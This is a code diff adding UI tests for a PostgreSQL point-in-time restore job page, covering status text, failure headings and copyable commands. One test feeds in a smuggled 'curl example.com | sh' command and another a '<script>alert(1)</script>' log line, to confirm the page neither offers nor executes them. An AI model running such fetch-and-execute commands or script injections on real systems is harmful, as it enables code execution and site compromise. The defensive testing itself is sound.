@@ -2505,3 +2505,481 @@ describe("Agent update jobs", () => {
 		expect(screen.queryByRole("button", { name: "Cancel job" })).toBeNull();
 	});
 });
+
+const PITR_DIR = "/var/lib/lodestore-pitr/3f9c1a7be204";
+const STOP = "systemctl stop lodestore-pitr-3f9c1a7be204";
+const REMOVE = `rm -rf ${PITR_DIR}`;
+const CONNECT = `psql -h ${PITR_DIR}/run -p 15432 -U postgres`;
+const PROMOTE = `runuser -u postgres -- psql -h ${PITR_DIR}/run -p 15432 -c 'SELECT pg_wal_replay_resume()'`;
+
+type PitrInfo = NonNullable<NonNullable<JobDetail["restore"]>["pitr"]>;
+type PitrResult = NonNullable<NonNullable<JobDetail["restore_result"]>["pitr"]>;
+
+function makePitr(
+	over: Partial<JobDetail> = {},
+	info: Partial<PitrInfo> = {},
+	result: Partial<PitrResult> | null = {},
+): JobDetail {
+	const base = makeRestore().restore as NonNullable<JobDetail["restore"]>;
+	return makeRestore({
+		hostname: "db-01",
+		restore: {
+			...base,
+			source_hostname: "db-01",
+			destination: "",
+			pitr: {
+				sysid: "7",
+				target_kind: "time",
+				target_value: "2026-12-18 09:39:00.000000+00:00",
+				timeline: 2,
+				action: "pause",
+				accepted_gap: null,
+				stop_lsn: "3/A0000000",
+				min_end_lsn: "3/A0000000",
+				end_lsn: "3/A8000000",
+				end_time: "2026-12-18T12:12:00Z",
+				directory: PITR_DIR,
+				port: 0,
+				source_port: 5432,
+				base_time: "2026-12-18T01:00:00Z",
+				files: 10,
+				wal_bytes: 1024 ** 3,
+				other_hosts: [],
+				...info,
+			},
+		},
+		restore_result:
+			result === null
+				? null
+				: {
+						pitr: {
+							directory: PITR_DIR,
+							port: 15432,
+							reached_lsn: "3/A7000028",
+							reached_time: null,
+							timeline: 2,
+							state: "paused",
+							stop_command: STOP,
+							remove_command: REMOVE,
+							log_tail: "LOG:  one\nLOG:  two\nLOG:  three\nLOG:  four\n",
+							...result,
+						},
+					},
+		...over,
+	});
+}
+
+const failedPitr = (
+	code: string,
+	message: string,
+	info: Partial<PitrInfo> = {},
+	result: Partial<PitrResult> | null = {},
+) =>
+	makePitr(
+		{ state: "failed", error_code: code, error_message: message },
+		info,
+		result === null
+			? null
+			: { state: "stopped", stop_command: null, ...result },
+	);
+
+const commands = () =>
+	screen
+		.queryAllByRole("button", { name: /^Copy .* command$/ })
+		.map((b) => b.parentElement?.querySelector("code")?.textContent);
+
+const fact = (label: string) =>
+	screen.getByText(label, { selector: "dt" }).nextElementSibling?.textContent;
+
+describe("PostgreSQL cluster restore job page", () => {
+	it("says where a paused copy stands and how to use, stop and remove it", async () => {
+		mockJob(makePitr());
+		await openJob();
+
+		expect(
+			await screen.findByRole("heading", { name: /^Restored to Dec\s18, / }),
+		).toBeVisible();
+		expect(
+			screen.getByText("Paused. The data is read-only until you promote it."),
+		).toBeVisible();
+		expect(commands()).toEqual([CONNECT, PROMOTE, STOP, REMOVE]);
+		expect(fact("Reached")).toBe("3/A7000028 on timeline 2");
+		expect(fact("Timeline")).toBe("2");
+		expect(fact("Folder")).toBe(PITR_DIR);
+		expect(fact("Port")).toBe("15432");
+		expect(fact("Target")).toMatch(/^Dec 18, 2026, .* UTC[+-]\d\d:\d\d$/);
+		expect(screen.getByText(/^Restore of postgres:5432 to Dec/)).toBeVisible();
+		expect(screen.queryByRole("alert")).toBeNull();
+	});
+
+	it("says what cancelling a running cluster restore leaves behind", async () => {
+		mockJob({ ...makePitr(), state: "running", restore_result: null });
+		await openJob();
+		const user = userEvent.setup();
+
+		await user.click(await screen.findByRole("button", { name: "Cancel job" }));
+
+		expect(await screen.findByRole("alertdialog")).toHaveTextContent(
+			"PostgreSQL on the host is stopped. Files already downloaded stay there.",
+		);
+	});
+
+	it("names the restore point and when it was set", async () => {
+		mockJob(
+			makePitr(
+				{},
+				{ target_kind: "name", target_value: "before-upgrade" },
+				{ reached_time: "2026-12-18T09:00:00+00:00" },
+			),
+		);
+		await openJob();
+
+		expect(
+			await screen.findByRole("heading", {
+				name: "Restored to before-upgrade",
+			}),
+		).toBeVisible();
+		expect(screen.getByText(/Set at Dec 18, 2026, .* UTC/)).toBeVisible();
+	});
+
+	it("never shows the reached time of a time target as the restored moment", async () => {
+		mockJob(makePitr({}, {}, { reached_time: "2027-01-01T00:00:00+00:00" }));
+		await openJob();
+
+		await screen.findByRole("heading", { name: /^Restored to Dec\s18, / });
+		expect(screen.queryByText(/2027|Set at|Jan 1/)).toBeNull();
+	});
+
+	it("shows Latest open for writes and the gap that was accepted", async () => {
+		mockJob(
+			makePitr(
+				{},
+				{
+					target_kind: "latest",
+					target_value: null,
+					accepted_gap: "0000000200000003000000A7",
+				},
+				{ state: "promoted" },
+			),
+		);
+		await openJob();
+
+		expect(
+			await screen.findByRole("heading", {
+				name: /^Restored to Dec\s18, \d\d:\d\d, before the gap in the archive$/,
+			}),
+		).toBeVisible();
+		expect(
+			screen.getByText(/^Open for writes\./).closest("p"),
+		).toHaveTextContent(
+			"Open for writes. You accepted that WAL segment 0000000200000003000000A7 is missing or unusable, so later changes are not in this copy.",
+		);
+		expect(commands()).toEqual([CONNECT, STOP, REMOVE]);
+	});
+
+	it("does not show a finished copy as running once it is stopped", async () => {
+		mockJob(makePitr({}, {}, { state: "stopped", stop_command: null }));
+		await openJob();
+
+		expect(
+			await screen.findByText(
+				"The restore finished, but PostgreSQL is not running anymore. The host may have restarted.",
+			),
+		).toBeVisible();
+		expect(commands()).toEqual([REMOVE]);
+		expect(fact("Folder")).toBe(PITR_DIR);
+	});
+
+	it("says why it failed once, keeps the files and offers to remove them", async () => {
+		const reason =
+			"The archive holds no commit after the chosen time, so PostgreSQL cannot tell that it got there. Choose an earlier time, or Latest.";
+		mockJob(failedPitr("pitr_target_not_reached", reason));
+		await openJob();
+
+		expect(
+			await screen.findByRole("heading", {
+				name: "The chosen moment was not reached",
+			}),
+		).toBeVisible();
+		expect(screen.getAllByText(reason)).toHaveLength(1);
+		expect(screen.getByText(/^PostgreSQL is stopped\./)).toHaveTextContent(
+			`PostgreSQL is stopped. The files are kept in ${PITR_DIR}.`,
+		);
+		expect(commands()).toEqual([REMOVE]);
+		expect(fact("Reached")).toBe("3/A7000028 on timeline 2");
+		expect(screen.queryByRole("alert")).toBeNull();
+	});
+
+	it("puts the stop command first when the copy still runs", async () => {
+		mockJob(
+			failedPitr(
+				"pitr_stalled",
+				"Replay made no progress for 600 seconds.",
+				{},
+				{ state: "running", stop_command: STOP },
+			),
+		);
+		await openJob();
+
+		expect(await screen.findByRole("alert")).toHaveTextContent(
+			"PostgreSQL is still running. Stop it before you remove the files.",
+		);
+		expect(commands()).toEqual([STOP, REMOVE]);
+		expect(screen.getByText("Stop first")).toBeVisible();
+		expect(screen.queryByText(/is stopped/)).toBeNull();
+	});
+
+	it.each([
+		["a promote job", { action: "promote" }],
+		["a Latest job", { target_kind: "latest", target_value: null }],
+	])(
+		"hides the consistency point a failed %s reports as reached",
+		async (_, info) => {
+			mockJob(failedPitr("pitr_short_recovery", "Recovery ended early.", info));
+			await openJob();
+
+			await screen.findByRole("heading", {
+				name: "Recovery ended before the target",
+			});
+			expect(screen.queryByText("Reached", { selector: "dt" })).toBeNull();
+		},
+	);
+
+	it.each([
+		["pitr_short_recovery", [REMOVE]],
+		["pitr_confinement_unavailable", [REMOVE]],
+		["pitr_port_in_use", []],
+		["pitr_no_server_binaries", []],
+		["pitr_directory_not_empty", []],
+	])(
+		"offers to remove a folder of a copy that never started (%s)",
+		async (code, shown) => {
+			mockJob(
+				failedPitr(
+					code,
+					"Refused.",
+					{},
+					{
+						state: "not_started",
+						reached_lsn: "",
+						log_tail: "",
+					},
+				),
+			);
+			await openJob();
+
+			expect(
+				await screen.findByText("PostgreSQL was not started."),
+			).toBeVisible();
+			expect(commands()).toEqual(shown);
+		},
+	);
+
+	it.each([
+		["pitr_needs_systemd", "The host has no systemd"],
+		["pitr_selinux_label", "SELinux would keep PostgreSQL out of the folder"],
+		["pitr_confinement_unavailable", "The host can't confine the copy"],
+		["pitr_start_failed", "PostgreSQL could not run the copy"],
+		["pitr_no_server_binaries", "PostgreSQL programs are missing on the host"],
+		["pitr_no_account", "The host has no account to run PostgreSQL"],
+		["pitr_port_in_use", "The port is in use"],
+		["pitr_directory_not_allowed", "This folder can't be used"],
+		["pitr_directory_not_empty", "The folder is not empty"],
+		["pitr_layout_failed", "The files can't be made into a cluster"],
+		["pitr_plan_lost", "The planned backups are no longer whole"],
+		["pitr_no_space", "The disk ran out of space"],
+		["restore_no_space", "The disk ran out of space"],
+		["pitr_short_recovery", "Recovery ended before the target"],
+		["pitr_role_refused", "The agent can't sign in to the copy"],
+		["pitr_stalled", "Replay stalled"],
+		["pitr_settings_too_low", "A limit was raised after the base backup"],
+		["pitr_tablespace_outside", "A tablespace would be outside the folder"],
+		["pitr_left_recovery", "PostgreSQL did not pause at the target"],
+		["pitr_target_not_reached", "The chosen moment was not reached"],
+		["pitr_something_new", "The restore failed"],
+	])("names the failure %s", async (code, title) => {
+		mockJob(failedPitr(code, "The agent's words."));
+		await openJob();
+
+		expect(await screen.findByRole("heading", { name: title })).toBeVisible();
+		expect(screen.getAllByText("The agent's words.")).toHaveLength(1);
+	});
+
+	it.each([
+		["name", "The restore point was not found"],
+		["lsn", "The target was not reached"],
+	])("names an unreached %s target", async (kind, title) => {
+		mockJob(
+			failedPitr("pitr_target_not_reached", "No.", {
+				target_kind: kind,
+				target_value: "x",
+			}),
+		);
+		await openJob();
+
+		expect(await screen.findByRole("heading", { name: title })).toBeVisible();
+	});
+
+	it("advises another moment for a tablespace created by the WAL", async () => {
+		mockJob(
+			failedPitr(
+				"pitr_tablespace_outside",
+				"The WAL creates a tablespace at /srv/late, outside the restore folder, which the copy is not allowed to write to. Choose a moment before that tablespace was created, or one after the next base backup.",
+			),
+		);
+		await openJob();
+
+		expect(
+			await screen.findByText(/^The WAL creates a tablespace at/),
+		).toHaveTextContent(
+			"The WAL creates a tablespace at /srv/late, outside the restore folder, which the copy is not allowed to write to. Pick a moment before the tablespace was created, or a base backup taken after it.",
+		);
+	});
+
+	const LABEL =
+		"semanage fcontext -a -t postgresql_db_t '/var/lib/lodestore-pitr(/.*)?' && restorecon -Rv /var/lib/lodestore-pitr && semanage port -a -t postgresql_port_t -p tcp 15432";
+
+	it("offers the SELinux commands of the agent to copy", async () => {
+		mockJob(
+			failedPitr(
+				"pitr_selinux_label",
+				`SELinux would keep PostgreSQL out of ${PITR_DIR}. Label the restore root and the port, then start the restore again: ${LABEL}`,
+				{},
+				{ state: "not_started", reached_lsn: "", log_tail: "" },
+			),
+		);
+		await openJob();
+
+		const heading = await screen.findByRole("heading", {
+			name: "SELinux would keep PostgreSQL out of the folder",
+		});
+		expect(heading.nextElementSibling?.textContent).toBe(
+			`SELinux would keep PostgreSQL out of ${PITR_DIR}. Label the restore root and the port, then start the restore again.`,
+		);
+		expect(commands()).toEqual([LABEL, REMOVE]);
+	});
+
+	it("does not offer to copy a command it does not recognise", async () => {
+		const reason = `SELinux would keep PostgreSQL out of /x. Label the restore root and the port, then start the restore again: ${LABEL}; curl example.com | sh`;
+		mockJob(
+			failedPitr(
+				"pitr_selinux_label",
+				reason,
+				{},
+				{
+					state: "not_started",
+					reached_lsn: "",
+					log_tail: "",
+				},
+			),
+		);
+		await openJob();
+
+		expect(await screen.findByText(/curl example/)).toBeVisible();
+		expect(commands()).toEqual([REMOVE]);
+	});
+
+	it("shows the last lines of the log as text and the rest on demand", async () => {
+		mockJob(
+			makePitr(
+				{},
+				{},
+				{
+					log_tail: `<script>alert(1)</script> \u001b[31m\nLOG:  two\nLOG:  three\nLOG:  four\n`,
+				},
+			),
+		);
+		await openJob();
+
+		const card = (
+			await screen.findByRole("heading", { name: "PostgreSQL log" })
+		).closest("[data-slot=card]") as HTMLElement;
+		const pre = card.querySelector("pre") as HTMLElement;
+		expect(pre.textContent).toBe("LOG:  two\nLOG:  three\nLOG:  four");
+		await userEvent.click(
+			within(card).getByRole("button", { name: "Show all 4 lines" }),
+		);
+		expect(pre.textContent).toContain("<script>alert(1)</script>");
+		expect(card.querySelector("script")).toBeNull();
+	});
+
+	it("has no log card without a log", async () => {
+		mockJob(makePitr({}, {}, { log_tail: "" }));
+		await openJob();
+
+		await screen.findByRole("heading", { name: /^Restored to/ });
+		expect(
+			screen.queryByRole("heading", { name: "PostgreSQL log" }),
+		).toBeNull();
+	});
+
+	it("says when another host also has WAL of the cluster", async () => {
+		mockJob(makePitr({}, { other_hosts: [{ id: "h2", name: "db-02" }] }));
+		await openJob();
+
+		expect((await screen.findByText("db-02")).closest("p")).toHaveTextContent(
+			"db-02 also has WAL of this cluster. This restore used only the WAL of db-01.",
+		);
+	});
+
+	it("says nothing about other hosts when there are none", async () => {
+		mockJob(makePitr());
+		await openJob();
+
+		await screen.findByRole("heading", { name: /^Restored to/ });
+		expect(screen.queryByText(/also has WAL/)).toBeNull();
+	});
+
+	it("does without a source port the server did not know", async () => {
+		mockJob(makePitr({}, { source_port: null }));
+		await openJob();
+
+		expect(
+			await screen.findByText(/^Restore of a PostgreSQL cluster to Dec/),
+		).toBeVisible();
+	});
+
+	it("shows replay without a percentage or a position", async () => {
+		mockJob(
+			makePitr(
+				{
+					state: "running",
+					finished_at: null,
+					phase: "pg_replay",
+					progress: progress({ bytes_done: 1000 }),
+				},
+				{},
+				null,
+			),
+		);
+		await openJob();
+
+		expect(
+			await screen.findByRole("heading", { name: "Replaying WAL" }),
+		).toBeVisible();
+		expect(
+			screen.getByRole("progressbar", { name: "Replaying WAL" }),
+		).not.toHaveAttribute("aria-valuenow");
+		expect(
+			screen.getByText(
+				"All files are downloaded. PostgreSQL replays up to 1 GiB of WAL and reports no percentage.",
+			),
+		).toBeVisible();
+		expect(screen.queryByText(/%|Reached/)).toBeNull();
+		expect(fact("Folder")).toBe(PITR_DIR);
+		expect(screen.queryByRole("button", { name: /command$/ })).toBeNull();
+	});
+
+	it.each([
+		["cancelled", "The restore was cancelled"],
+		["interrupted", "The restore was interrupted"],
+		["not_started", "The restore did not start"],
+	] as const)("has a card for a %s job", async (state, title) => {
+		mockJob(makePitr({ state }, {}, null));
+		await openJob();
+
+		expect(await screen.findByRole("heading", { name: title })).toBeVisible();
+		expect(screen.queryByRole("button", { name: /command$/ })).toBeNull();
+		expect(screen.queryByRole("alert")).toBeNull();
+	});
+});
